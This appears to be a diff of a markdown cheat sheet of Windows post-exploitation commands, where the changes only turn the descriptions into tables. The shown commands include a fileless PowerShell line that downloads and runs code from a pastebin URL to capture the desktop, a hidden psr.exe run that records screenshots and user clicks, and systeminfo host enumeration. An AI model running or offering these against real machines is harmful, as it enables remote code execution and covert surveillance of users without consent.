@@ -18,7 +18,7 @@
 
 |⭕ Description|🔑 Privileges|📟 Interpreter|
 |---|---|---|
-|target host enumeration|UserLand|cmd\|powershell|
+|target host enumeration|UserLand|cmd Or powershell|
 
     systeminfo|findstr "Host OS Type"
 
@@ -40,13 +40,21 @@
 
 <br />
 
-⭕ Capture desktop screenshot and save to TMP (FileLess) 🔑 **Privileges:** UserLand
+|⭕ Description|🔑 Privileges|📟 Interpreter|
+|---|---|---|
+|Capture desktop screenshot and save to TMP (FileLess)|UserLand|powershell|
 
     iex(iwr("https://pastebin.com/raw/L8BVTDV6"))
 
-⭕ Capture screenshots and userclicks for 4 seconds (storage: $Env:TMP) 🔑 **Privileges:** UserLand
+<br />
+
+|⭕ Description|🔑 Privileges|📟 Interpreter|
+|---|---|---|
+|Capture screenshots and userclicks for 4 seconds (storage: $Env:TMP)|UserLand|cmd Or powershell|
 
     psr.exe /start /output $Env:TMP\SHot.zip /sc 1 /gui 0;Start-Sleep -Seconds 4;psr.exe /stop
+
+<br />
 
 ⭕ List Host Schedule Tasks. 🔑 **Privileges:** UserLand
 
